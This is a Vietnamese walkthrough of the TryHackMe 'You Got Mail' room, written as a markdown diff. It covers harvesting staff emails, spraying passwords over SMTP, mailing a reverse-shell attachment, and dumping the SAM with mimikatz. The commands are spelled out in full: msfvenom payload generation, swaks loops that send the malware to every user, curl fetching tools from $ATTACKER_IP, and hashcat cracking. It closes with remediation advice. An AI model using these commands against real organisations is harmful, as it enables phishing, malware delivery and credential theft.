@@ -1,0 +1,210 @@
+---
+title: 'You Got Mail'
+description: 'Thu thập email nhân viên từ trang tĩnh, spray qua SMTP bằng wordlist CeWL, gửi file đính kèm độc hại cho mọi user để lấy foothold, rồi dump SAM bằng mimikatz để lấy hash Administrator.'
+date: 2026-08-01
+platform: tryhackme
+room: 'You Got Mail'
+roomUrl: 'https://tryhackme.com/room/yougotmail'
+difficulty: medium
+tags:
+  - 'web'
+  - 'windows'
+  - 'brute-force'
+  - 'password-cracking'
+  - 'rce'
+  - 'privesc'
+vulnClasses:
+  - 'weak credentials'
+  - 'username enumeration'
+  - 'weak cryptographic hash'
+  - 'reversible secret storage'
+translation: done
+draft: false
+---
+
+## **TryHackMe: You Got Mail — Thu Thập Email, Spray Mật Khẩu SMTP, File Đính Kèm Độc Hại, Và Dump SAM Bằng mimikatz**
+
+_Walkthrough cho phòng boot2root Windows "You Got Mail" trên TryHackMe. Máy chạy toàn bộ stack mail hMailServer bên cạnh một trang marketing tĩnh. Ta thu thập các địa chỉ email nhân viên, dùng CeWL dựng wordlist từ chính trang web, spray qua SMTP để lấy mật khẩu một hộp thư, rồi gửi một file đính kèm reverse shell cho mọi user — một người mở nó và trao cho ta shell. User foothold nằm trong nhóm Administrators cục bộ trên một máy đã tắt real-time protection, nên mimikatz dump SAM và ta mang về hash NTLM của Administrator._
+
+> Flag, mật khẩu và hash được che. IP máy tấn công hiển thị dưới dạng `$ATTACKER_IP` và octet log mục tiêu là `10.x.x.x`. You Got Mail là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác được thực hiện trên mục tiêu được phép đó.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+nmap cho thấy stack **hMailServer** — SMTP (25/587), POP3 (110), IMAP (143) — cùng RDP và WinRM. Trang tĩnh tại `brownbrick.co` liệt kê đội ngũ ở trang menu, từ đó ta thu được sáu **địa chỉ email** `@brownbrick.co`. **CeWL** cào trang web thành wordlist mật khẩu, và **Hydra** spray nó qua SMTP 587 → `lhedvig:<redacted>`. Có cred mail hợp lệ, ta dựng một **`.exe`** **`windows/x64/shell_reverse_tcp`** **bằng msfvenom** và dùng **swaks / sendemail** gửi nó làm file đính kèm tới mọi địa chỉ đã thu → một user (**wrohit**) mở nó → reverse shell và **user.txt**. `whoami /groups` cho thấy wrohit ở trong **BUILTIN\\Administrators** và `Get-MpComputerStatus` cho thấy **real-time protection đã tắt**, nên ta thả **mimikatz**, chạy `privilege::debug` → `token::elevate` (SYSTEM) → **`lsadump::sam`**, lấy được **hash NTLM của Administrator** (chiếm trọn máy). Tiện tay, ta crack NTLM của wrohit bằng hashcat và đọc MD5 admin hMailServer từ `hMailServer.INI`.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT      STATE SERVICE        VERSION
+25/tcp    open  smtp           hMailServer smtpd
+110/tcp   open  pop3           hMailServer pop3d
+135/tcp   open  msrpc          Microsoft Windows RPC
+139/tcp   open  netbios-ssn    Microsoft Windows netbios-ssn
+143/tcp   open  imap           hMailServer imapd
+445/tcp   open  microsoft-ds
+587/tcp   open  smtp           hMailServer smtpd
+3389/tcp  open  ms-wbt-server  Microsoft Terminal Services   # host: BRICK-MAIL
+5985/tcp  open  http           Microsoft HTTPAPI httpd 2.0    # WinRM
+```
+
+Toàn bộ máy là một mail server (`BRICK-MAIL`). Điểm xâm nhập theo thiết kế chính là luồng mail: SMTP dùng để vừa spray cred vừa phát tán payload.
+
+### **Bước 1 — Thu thập email nhân viên**
+
+Phòng cũng cấp một trang tĩnh tại `https://brownbrick.co/`. Trang "Our Team" (`/menu.html`) liệt kê nhân viên, từ đó ta dựng danh sách địa chỉ:
+
+```text
+oaurelius@brownbrick.co
+tchikondi@brownbrick.co
+wrohit@brownbrick.co
+pcathrine@brownbrick.co
+lhedvig@brownbrick.co
+fstamatis@brownbrick.co
+```
+
+Chính trang web là một kho mật khẩu có sẵn. **CeWL** cào nó thành wordlist:
+
+```text
+cewl --lowercase https://brownbrick.co/ > wordlists1.txt
+wc -l wordlists1.txt      # 191 words
+```
+
+### **Bước 2 — Spray wordlist qua SMTP**
+
+Hydra thử từng địa chỉ đã thu với danh sách CeWL trên cổng submission (587). Một hộp thư gục:
+
+```text
+hydra -L emails.txt -P wordlists1.txt smtp://$IP -s 587 -t 16 -v
+# [587][smtp] host: 10.x.x.x  login: lhedvig@brownbrick.co  password: <redacted>
+```
+
+<Callout type="insight">
+
+Trang web mục tiêu vừa là nguồn **username** vừa là nguồn **mật khẩu**. Cào trang đội ngũ cho ta các hộp thư hợp lệ, còn CeWL biến chính từ vựng của trang thành một wordlist tập trung — một đợt spray không cần list ngoài và không vướng khoá tài khoản, vì SMTP AUTH ở đây không có rate-limit lẫn lockout.
+
+</Callout>
+
+### **Bước 3 — Gửi file đính kèm reverse shell (foothold → user.txt)**
+
+Có một sender hợp lệ, ta có thể gửi mail cho các user khác. Dựng file thực thi reverse shell:
+
+```text
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER_IP LPORT=4444 -f exe -o revshell.exe
+```
+
+Rồi xác thực là `lhedvig` và gửi file đính kèm tới mọi địa chỉ đã thu. `swaks` điều khiển bởi `xargs`:
+
+```text
+xargs -I {} swaks --to "{}" --from "lhedvig@brownbrick.co" --header "Subject: Click here." \
+  --body "see attached file" --attach-type application/octet-stream --attach revshell.exe \
+  --server $IP --port 25 --timeout 20s --auth LOGIN \
+  --auth-user lhedvig@brownbrick.co --auth-password '<redacted>' < emails.txt
+```
+
+Hoặc cùng ý tưởng với `sendemail`:
+
+```text
+for email in $(cat emails.txt); do
+  sendemail -f "lhedvig@brownbrick.co" -t "$email" -u "test" -m "test" \
+    -a revshell.exe -s $IP:25 -xu "lhedvig@brownbrick.co" -xp '<redacted>'
+done
+```
+
+Một user mô phỏng mở file đính kèm và shell đổ về — ta là **wrohit**:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> C:\Mail\Attachments>
+type C:\Users\wrohit\Desktop\flag.txt
+# THM{<redacted>}
+```
+
+### **Bước 4 — Dump SAM bằng mimikatz → hash Administrator (SYSTEM)**
+
+Hai điều khiến việc leo thang trở nên tầm thường. wrohit là admin cục bộ:
+
+```text
+whoami /groups
+# BUILTIN\Administrators ... Enabled group
+```
+
+và real-time protection của Defender đã tắt:
+
+```text
+Get-MpComputerStatus
+# RealTimeProtectionEnabled : False
+# IsTamperProtected         : False
+```
+
+Nên ta upload mimikatz và dump SAM cục bộ. `token::elevate` mạo danh SYSTEM, rồi `lsadump::sam` đọc mọi hash cục bộ:
+
+```text
+curl http://$ATTACKER_IP/mimikatz.exe -o mimikatz.exe
+mimikatz.exe
+mimikatz # privilege::debug
+mimikatz # token::elevate
+#   -> NT AUTHORITY\SYSTEM
+mimikatz # lsadump::sam
+# RID 500  Administrator  Hash NTLM: <redacted>
+# RID 1014 wrohit         Hash NTLM: <redacted>
+```
+
+Hash Administrator RID-500 là quyền kiểm soát toàn bộ máy (pass-the-hash qua WinRM/RDP).
+
+### **Bước 5 — Crack chiến lợi phẩm**
+
+NTLM của wrohit crack tức thì với rockyou:
+
+```text
+hashcat -m 1000 -a 0 wrohit_ntlm_hash.txt /usr/share/wordlists/rockyou.txt
+# <ntlm>:<redacted>   (cracked)
+```
+
+và mật khẩu admin hMailServer được lưu dưới dạng **MD5** trần trong INI — đảo ngược dễ dàng:
+
+```text
+type "C:\Program Files (x86)\hMailServer\Bin\hMailServer.INI"
+# [Security]
+# AdministratorPassword=<md5-hash>
+hashcat -m 0 -a 0 admin_hash.txt /usr/share/wordlists/rockyou.txt
+# <md5>:<redacted>   (cracked)
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — từ không xác thực lên chiếm trọn máy (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`\*\***).\*\* Một trang đội ngũ công khai lộ các hộp thư hợp lệ; chính trang đó gieo wordlist để lấy mật khẩu một hộp thư qua dịch vụ SMTP không có lockout; hộp thư đó đủ để phát tán mã độc cho mọi đồng nghiệp; người dùng click là admin cục bộ trên máy đã tắt real-time protection, nên SAM — gồm cả hash NTLM Administrator RID-500 — bị dump sạch. Thêm vào đó, cred admin hMailServer nằm trong file cấu hình dưới dạng MD5 trần.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Rate-limit và khoá SMTP AUTH**, và bắt buộc mật khẩu hộp thư mạnh, duy nhất — một từ lấy từ trang web không bao giờ được mở khoá một hộp thư.
+2. **Lọc file đính kèm thực thi** tại gateway và strip/sandbox payload `.exe`; đào tạo người dùng về file đính kèm không mong đợi.
+3. **Không chạy user thường ngày dưới quyền admin cục bộ**, và **giữ real-time protection và tamper protection của Defender bật** để chặn và ghi log việc mimikatz truy cập SAM.
+4. **Ngừng lưu mật khẩu admin hMailServer dưới dạng MD5** — chuyển sang một KDF có salt hiện đại, và hạn chế quyền đọc `hMailServer.INI`.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Website công ty là wordlist của kẻ tấn công.** Trang đội ngũ cho username; CeWL biến lời marketing thành các phỏng đoán mật khẩu hiệu quả.
+- **Mail server là kênh phát tán, không chỉ là mục tiêu.** Một hộp thư hợp lệ cho phép phish mọi user khác từ bên trong domain tin cậy.
+- **Admin cục bộ + không real-time protection = dump SAM tức thì.** `token::elevate` + `lsadump::sam` của mimikatz là toàn bộ phần privesc.
+- **File cấu hình làm lộ bí mật.** `hMailServer.INI` lưu MD5 trần là chiến lợi phẩm đảo ngược được, nằm sẵn trên đĩa.
+
+Cảm ơn bạn đã đọc. You Got Mail cho thấy rõ con đường dễ nhất vào một máy Windows thường là luồng mail và con người phía sau nó — recon website, spray dịch vụ, và để một cú click cả tin lo nốt phần còn lại.
